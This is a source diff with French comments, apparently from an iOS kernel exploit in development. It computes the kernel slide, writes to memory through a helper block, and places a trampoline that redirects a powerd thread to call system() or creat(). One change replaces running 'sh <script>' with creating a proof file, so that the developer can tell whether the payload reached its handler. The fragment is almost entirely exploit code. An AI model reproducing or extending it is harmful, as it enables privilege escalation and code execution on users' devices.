@@ -1939,7 +1939,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v208 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
+            @"B1b_SYNC v210 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
             @"chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, troOffset, troChunk]];
 
@@ -2015,7 +2015,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S39 (v208): script dans le tmp du conteneur (11 qwords, inscriptible) =====
+        // ===== S39 (v210): test creat dans le conteneur courant (discriminant) =====
         //
         // v200 a mesure l'appel systeme du fil de powerd :
         //   S37_SYSCALL pc=0x245f091e4 m24=d2803350 m28=d4001001
@@ -2103,6 +2103,15 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         // `<conteneur>/tmp/x` fait 84 octets, donc la commande en fait 87, soit
         // 11 qwords — le budget qui arme correctement (ast=0, 47 operations),
         // alors que 12 qwords epuise l'ANE.
+        //
+        // v210 : test discriminant.  v208b et la tentative 2 de la serie ont
+        // livre (livre=1) sans produire de preuve, alors qu'en v205 le
+        // trampoline creat avait bien cree son fichier.  x0 et la charge utile
+        // sont donc corrects, et c'est system() — donc posix_spawn — qui
+        // echoue.  On vise creat avec `<tmp du conteneur courant>/D` : si le
+        // fichier existe, la livraison et la charge utile sont bonnes et le
+        // probleme est specifique a system() ; s'il n'existe pas, la livraison
+        // n'a pas atteint le handler.
         {
             int (^wF2B)(uint64_t, uint64_t) = ^int(uint64_t a, uint64_t v) {
                 for (int i = 0; i < 6; i++) {
@@ -2140,7 +2149,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             NSString *proofPath =
                 [NSTemporaryDirectory() stringByAppendingPathComponent:@"r"];
             NSString *deliveredPath =
-                [NSHomeDirectory() stringByAppendingPathComponent:@"D"];
+                [NSTemporaryDirectory() stringByAppendingPathComponent:@"D"];
             if (inject) {
                 [[NSFileManager defaultManager] removeItemAtPath:proofPath
                                                           error:nil];
@@ -2375,7 +2384,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     void *ex = dlsym(RTLD_DEFAULT, "_exit");
                     uint64_t exitAddr = ((uint64_t)(uintptr_t)ex) &
                         0x7fffffffffULL;
-                    void *sy = dlsym(RTLD_DEFAULT, "system");
+                    void *sy = dlsym(RTLD_DEFAULT, "creat");
                     uint64_t systemAddr = ((uint64_t)(uintptr_t)sy) &
                         0x7fffffffffULL;
                     // v205 : plus de lecture de slide.  Les deux slides sont
@@ -2403,8 +2412,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     int wTramp0 = wF2B(trampAddr, targetSystem);
                     b1bOps++;
                     char cmd[200] = {0};
-                    snprintf(cmd, sizeof(cmd), "sh %s",
-                             scriptPath.fileSystemRepresentation);
+                    snprintf(cmd, sizeof(cmd), "%s",
+                             deliveredPath.fileSystemRepresentation);
                     size_t cmdLen = strlen(cmd);
                     int nq = (int)((cmdLen + 1 + 7) / 8);
                     if (nq > 25) nq = 25;
